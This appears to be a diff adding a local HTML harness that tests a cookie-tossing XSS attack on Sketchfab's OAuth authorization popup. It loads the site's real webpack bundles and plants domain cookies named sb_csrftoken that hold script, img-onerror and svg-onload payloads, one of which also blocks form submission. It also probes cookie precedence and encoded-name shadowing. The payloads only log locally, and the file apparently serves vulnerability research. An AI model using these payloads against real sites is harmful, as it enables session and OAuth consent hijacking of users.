@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>i8702 harness</title>
+<script>
+// Local harness. Cookies are set on THIS origin only. Form goes to a dead address on THIS origin.
+var Q=new URLSearchParams(location.search),CASE=Q.get('case')||'show',HOST=location.hostname,DIR=location.pathname.replace(/[^\/]*$/,'');
+var LK='i8702log';
+function L(m){var a=JSON.parse(localStorage.getItem(LK)||'[]');a.push(Math.round(performance.timeOrigin+performance.now())%10000000+' '+CASE+' '+m);localStorage.setItem(LK,JSON.stringify(a));}
+var NAMES=['sb_csrftoken','sb_csrfto%6Ben','oauth_step','oauth_connected_service'];
+function wipe(){NAMES.forEach(function(n){['','; domain='+HOST].forEach(function(d){['/',DIR].forEach(function(p){document.cookie=n+'=; expires=Thu, 01 Jan 1970 00:00:00 GMT; path='+p+d+'; secure';});});});}
+function hostc(n,v,p){document.cookie=n+'='+v+'; path='+(p||'/')+'; secure';}
+function domc(n,v,p){document.cookie=n+'='+v+'; domain='+HOST+'; path='+(p||'/')+'; secure';}
+function mine(){return document.cookie.split(/; */).filter(function(c){return /^(sb_csrf|oauth_)/.test(c);}).join(' | ');}
+var MARK=function(x){return "L('PAYLOAD RAN "+x+" on '+document.domain);document.documentElement.setAttribute('data-ran','"+x+"')";};
+var STOP=";HTMLFormElement.prototype.submit=function(){L('submit() blocked by payload')}";
+var P={
+ script:'"><script>'+MARK('script')+'<\/script>',
+ img:'"><img src=x onerror="'+MARK('img')+'">',
+ svg:'"><svg onload="'+MARK('svg')+'">',
+ scriptstop:'"><script>'+MARK('scriptstop')+STOP+'<\/script>',
+ plain:'PLAINTOKEN'
+};
+var n=+(sessionStorage.getItem('n_'+CASE)||0)+1;sessionStorage.setItem('n_'+CASE,n);
+</script></head><body>
+<div class="popup-container popup-oauth loading">
+<form id="authorizationForm" class="popup" method="post" action="dead-i8702">
+<input type="hidden" name="csrfmiddlewaretoken" value="SERVERTOKEN">
+<input type="hidden" name="state" value="x" id="id_state">
+<input type="submit" disabled name="allow" value="Accept">
+</form></div><pre id="out"></pre>
+<script>
+var B='https://static.sketchfab.com/static/builds/web/dist/';
+self.webpackChunksketchfab=[];
+['8a687a5156dadc24ce93a0f36ac87374','bc8e3f5f2b678b1def38df63f34ce14d','fd3570ce9497bf551397979b128ca7d9','5a298722f218e773c03d1e7f7a71bca1','da8ed87c0adc4ddd8992e5e8cbf906fc','c5202f8dd644ff29d0e0afb06dd83c4d','f410ba59129974ef94aa8639682883f3','b60d78996af48708d0e0d42c2b90490b','962d0f73ab086e3ab31c480eb76b8043','b2f076a8b48f66dcdbeae10fe4faea01'].forEach(function(f){document.write('<script src="'+B+f+'-v2.js"><\/script>');});
+</script>
+<script>
+var M={};self.webpackChunksketchfab.forEach(function(c){for(var k in c[1])M[k]=c[1][k];});
+var C={},STUB={'1qsc':{},'jQKg':{Z:{logout:function(){L('logout stub');return new Promise(function(){});}}}};
+function R(id){if(STUB[id])return STUB[id];if(C[id])return C[id].exports;if(!M[id])throw new Error('no module '+id);var m=C[id]={id:id,exports:{},loaded:false};M[id].call(m.exports,m,m.exports,R);m.loaded=true;return m.exports;}
+R.d=function(e,d){for(var k in d)if(R.o(d,k)&&!R.o(e,k))Object.defineProperty(e,k,{enumerable:true,get:d[k]});};
+R.o=function(o,k){return Object.prototype.hasOwnProperty.call(o,k);};
+R.r=function(e){Object.defineProperty(e,'__esModule',{value:true});};
+R.n=function(m){var g=m&&m.__esModule?function(){return m.default;}:function(){return m;};R.d(g,{a:g});return g;};
+R.g=self;R.nmd=function(m){m.paths=[];if(!m.children)m.children=[];return m;};R.hmd=R.nmd;R.m=M;R.c=C;
+function reader(){return R('TxBr').ZP.get('sb_csrftoken');}
+function show(){document.getElementById('out').textContent=JSON.stringify(JSON.parse(localStorage.getItem(LK)||'[]'),null,1);}
+function runSink(){L('load#'+n+' cookies: '+mine());L('jquery '+R('Hjnd').fn.jquery+' nv4P '+(typeof R('nv4P').Z));R('yx4C');L('after yx4C, ran='+document.documentElement.getAttribute('data-ran')+' form='+document.getElementById('authorizationForm').innerHTML.replace(/\s+/g,' ').slice(0,420));}
+addEventListener('pagehide',function(){L('pagehide load#'+n);});
+try{
+ if(CASE==='clean'){wipe();localStorage.removeItem(LK);sessionStorage.clear();document.getElementById('out').textContent='cleaned; left: '+mine();}
+ else if(CASE==='prec'){
+  var E=encodeURIComponent,T=[
+   ['1 host then domain, both path=/',function(){hostc('sb_csrftoken','HOST');domc('sb_csrftoken','DOM');}],
+   ['2 domain then host, both path=/',function(){domc('sb_csrftoken','DOM');hostc('sb_csrftoken','HOST');}],
+   ['3 host, domain, host refreshed same value',function(){hostc('sb_csrftoken','HOST');domc('sb_csrftoken','DOM');hostc('sb_csrftoken','HOST');}],
+   ['3b host, domain, host rewritten new value',function(){hostc('sb_csrftoken','HOST');domc('sb_csrftoken','DOM');hostc('sb_csrftoken','HOST2');}],
+   ['4 host path=/, domain longer path',function(){hostc('sb_csrftoken','HOST');domc('sb_csrftoken','DOM',DIR);}],
+   ['5 encoded name sb_csrfto%6Ben domain after host',function(){hostc('sb_csrftoken','HOST');domc('sb_csrfto%6Ben','DOM');}],
+   ['5b encoded name domain before host',function(){domc('sb_csrfto%6Ben','DOM');hostc('sb_csrftoken','HOST');}],
+   ['6 encoded value',function(){domc('sb_csrftoken',E('"><b a=\'1\'>;%+\u00e9</b>'));}],
+   ['7 raw quotes and brackets',function(){domc('sb_csrftoken','"><b a=\'1\'>x</b>');}],
+   ['8 raw semicolon',function(){domc('sb_csrftoken','"><b>a;b</b>');}],
+   ['9 other cookie with bad percent',function(){domc('sb_csrftoken','DOM');domc('oauth_step','%E0%A4%A');}]
+  ];
+  T.forEach(function(t){wipe();t[1]();L(t[0]+' => raw: '+mine()+' => reader: '+reader());});wipe();show();
+ }
+ else if(CASE==='show')show();
+ else{
+  var parts=CASE.split('-'),pl=P[parts[0]],conn=parts[1]!=='noconn';
+  if(n===1){wipe();hostc('sb_csrftoken','REALTOKEN');domc('sb_csrftoken',encodeURIComponent(pl));domc('oauth_step','2');if(conn)domc('oauth_connected_service','x');}
+  if(n>4){L('loop guard hit at load#'+n);wipe();show();}
+  else runSink();
+ }
+}catch(e){L('ERR '+e.message);show();}
+</script></body></html>
